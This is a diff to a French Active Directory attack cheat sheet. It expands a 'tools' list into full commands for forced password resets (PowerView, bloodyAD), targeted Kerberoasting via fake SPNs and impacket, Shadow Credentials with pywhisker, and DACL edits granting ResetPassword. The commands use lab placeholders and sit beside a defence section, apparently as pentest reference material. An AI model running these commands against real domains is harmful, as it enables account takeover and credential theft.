@@ -35,5 +35,7 @@ sections:
       - "**Parade** : revoir les délégations de droits, surveiller ces attributs."
   - titre: Outils
     points:
-      - "PowerView `Set-DomainUserPassword` (LDAPS), `Set-DomainObject`"
-      - "`pywhisker`, `targetedKerberoast`"
+
+      - "Mot de passe (LDAPS ou droit étendu) : PowerView `Set-DomainUserPassword -Identity cible -AccountPassword (ConvertTo-SecureString 'NouveauMdp1!' -AsPlainText -Force) -Verbose` ; BloodyAD `bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp set password cible 'NouveauMdp1!'`."
+      - "Kerberoasting ciblé : `Set-DomainObject cible -Set @{serviceprincipalname='fake/meme'}` puis `impacket-GetUserSPNs domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10 -request-user cible -outputfile cible.txt`, et `Set-DomainObject cible -Clear serviceprincipalname` ; `targetedKerberoast.py -d domaine.lab -u utilisateur -p motdepasse --request-user cible` fait les trois."
+      - "Shadow Credentials : `pywhisker -d domaine.lab -u utilisateur -p motdepasse --target cible --add` (fiche dédiée) ; `impacket-dacledit -action write -target cible -principal utilisateur -rights ResetPassword` pour un reset durable."
